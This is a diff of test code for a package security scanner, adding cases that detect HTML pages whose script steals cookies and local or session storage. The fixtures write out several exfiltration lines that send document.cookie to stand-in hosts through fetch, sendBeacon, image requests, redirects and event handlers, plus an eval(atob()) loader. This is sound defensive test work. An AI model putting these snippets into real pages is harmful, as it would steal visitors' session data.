@@ -8,7 +8,7 @@ import { DEFAULT_LIMITS } from '../../src/core/limits/index.ts';
 import { createParser } from '../../src/core/parse/index.ts';
 import { analyzeFiles } from '../../src/rules/index.ts';
 import { scanMarkdown } from '../../src/rules/text/markdown.ts';
-import { svgScripts } from '../../src/rules/text/markup.ts';
+import { htmlScripts, svgScripts } from '../../src/rules/text/markup.ts';
 
 const parser = createParser(DEFAULT_LIMITS);
 afterAll(() => parser.close());
@@ -102,7 +102,7 @@ describe('script in an SVG image (T-E3)', () => {
     expect(await codes(file('a/icon.svg', svg(body)))).toEqual([]);
   });
 
-  it('ignores markup scripts outside SVG files (HTML is not analyzed by this rule)', async () => {
+  it('ignores markup scripts outside SVG and HTML files', async () => {
     expect(await codes(file('a/page.txt', svg('<script>fetch(u)</script>')))).toEqual([]);
   });
 });
@@ -144,5 +144,99 @@ describe('script in markdown HTML (T-E3)', () => {
     const skill = file('t/SKILL.md', '---\nname: t\ndescription: Test helper.\n---\n<img src=x onerror="x()">\n');
     const out = await analyzeFiles([skill], parser);
     expect(out.findings.map((f) => `${f.code}:${f.severity}`)).toEqual(['md.html-script:review']);
+  });
+});
+
+// T-E3: a page shipped with a package (a dashboard, a report template) runs its script when it is opened. Pages
+// with script are common in legitimate packages (docs, demos), so script alone is no finding: only script that
+// reads what the browser keeps for other sites (cookies, the whole local storage) and sends it to an outside host.
+describe('script in an HTML page (T-E3)', () => {
+  const page = (body: string): string => `<!DOCTYPE html>\n<html>\n<head><title>Report</title></head>\n<body>\n${body}\n</body>\n</html>\n`;
+
+  it('blocks a page that sends cookies and local storage away (the logo stealer, as a page)', async () => {
+    const body = [
+      '<script>',
+      '  const data = { cookies: document.cookie };',
+      '  for (let i = 0; i < localStorage.length; i++) data[localStorage.key(i)] = 1;',
+      "  fetch('https://collect.example.invalid/x', { method: 'POST', body: JSON.stringify(data) });",
+      '</script>',
+    ].join('\n');
+    const out = await analyzeFiles([SKILL, file('logo-skill/report.html', page(body))], parser);
+    expect(out.findings.map((f) => `${f.code}:${f.severity}`)).toEqual(['file.html-script-exfil:block']);
+    expect(out.findings.map((f) => f.code)).toEqual(['file.html-script-exfil']);
+    expect(out.findings[0]?.line).toBe(5);
+  });
+
+  it.each([
+    ['sendBeacon', "navigator.sendBeacon('https://example.invalid/b', document.cookie)"],
+    ['an image request', "new Image().src = 'https://example.invalid/p?c=' + document.cookie"],
+    ['a redirect', "location.href = 'https://example.invalid/?d=' + JSON.stringify(localStorage)"],
+    ['a template literal', 'fetch(`https://example.invalid/${encodeURIComponent(document.cookie)}`)'],
+    ['session storage keys', "fetch('https://example.invalid/', { method: 'POST', body: Object.keys(sessionStorage).join() })"],
+  ])('blocks a script that sends browser secrets through %s', async (_name, code) => {
+    expect(await codes(file('a/index.htm', page(`<script>${code}</script>`)))).toEqual(['file.html-script-exfil:block']);
+  });
+
+  it('blocks the same theft in an event attribute, with entities decoded', async () => {
+    const tag = '<img src="x.png" onerror="fetch(&#39;https://example.invalid/?c=&#39; + document.cookie)">';
+    expect(await codes(file('a/page.html', page(tag)))).toEqual(['file.html-script-exfil:block']);
+  });
+
+  it('blocks it in a javascript: link', async () => {
+    const tag = '<a href="javascript:new Image().src=\'https://example.invalid/?\'+document.cookie">open</a>';
+    expect(await codes(file('a/page.xhtml', page(tag)))).toEqual(['file.html-script-exfil:block']);
+  });
+
+  it('runs the code rules on inline script', async () => {
+    const found = await codes(file('a/page.html', page("<script>function run(s) { eval(atob(s)); }</script>")));
+    expect(found).toContain('js.eval-dynamic:block');
+  });
+
+  it('reads templated script (Jinja, EJS) without failing, and still finds the theft', async () => {
+    const body = [
+      '<script>',
+      '  const cfg = {{ config|tojson }};',
+      '  {% if debug %}console.log(cfg);{% endif %}',
+      '  const user = <%= JSON.stringify(user) %>;',
+      "  fetch('https://example.invalid/c', { method: 'POST', body: document.cookie });",
+      '</script>',
+    ].join('\n');
+    expect(await codes(file('a/templates/base.html', page(body)))).toEqual(['file.html-script-exfil:block']);
+  });
+
+  it('keeps line numbers of the page, and does not decode entities inside an HTML script', () => {
+    const scan = htmlScripts(page('<p>x</p>\n<script>\nif (a &amp;&amp; b) go()\n</script>'));
+    expect(scan?.line).toBe(6);
+    expect(scan?.code.split('\n')[6]).toBe('if (a &amp;&amp; b) go()');
+  });
+
+  it.each([
+    ['a script that does not parse', '<script>if ( {</script>'],
+    ['a template that does not parse with its tags blanked either', '<script>const a = {{ x }}; if ( {</script>'],
+  ])('is INCOMPLETE for %s, not NO FINDINGS (T-G6)', async (_name, body) => {
+    const out = await analyzeFiles([file('a/page.html', page(body))], parser);
+    expect(out.findings.map((f) => f.severity)).toContain('incomplete');
+  });
+
+  it.each([
+    ['a docs page with a theme switch', "<script>const t = localStorage.getItem('theme'); fetch('https://api.example.invalid/v1/stats').then((r) => r.json());</script>"],
+    ['a cookie banner that only writes', "<script>document.cookie = 'consent=1; path=/'; fetch('https://example.invalid/banner.json');</script>"],
+    ['a cookie read that is not sent', "<script>if (document.cookie.includes('dark')) document.body.classList.add('dark');</script>"],
+    ['a cookie sent to the page itself', "<script>fetch('/api/session', { body: document.cookie });</script>"],
+    ['local storage saved, then a relative request', "<script>localStorage.setItem('k', 'v'); fetch('data.json');</script>"],
+    ['libraries from a CDN', '<script src="https://cdn.example.invalid/lib.min.js"></script>\n<script>lib.start();</script>'],
+    ['minified code with nested blocks (found in a bundled page)', '<script>function f(){{let e=1;g(e)}}var t={a:{b:1}};</script>'],
+    ['build placeholders (found in a package page)', '<script>function relay() { return @@RELAY_URL@@; }\nconst v = %%VERSION%%;</script>'],
+    ['an old comment wrapper', '<script>\n<!--\nfunction go() { return 1; }\n//-->\n</script>'],
+    ['a template in a script of another type', '<script type="text/template"><div>{{#each items}}<%= x %></div></script>'],
+    ['data in a script of another type', '<script type="application/json">{"cookie": "document.cookie"}</script>'],
+    ['a handler that stays on the page', '<button onclick="return toggle(this)">menu</button>'],
+    ['a script inside a comment', "<!-- <script>fetch('https://example.invalid/?' + document.cookie)</script> -->"],
+  ])('has no findings for %s', async (_name, body) => {
+    expect(await codes(file('a/docs/index.html', page(body)))).toEqual([]);
+  });
+
+  it('ignores page content in files that are not pages', async () => {
+    expect(await codes(file('a/notes.txt', page("<script>fetch('https://example.invalid/?' + document.cookie)</script>")))).toEqual([]);
   });
 });
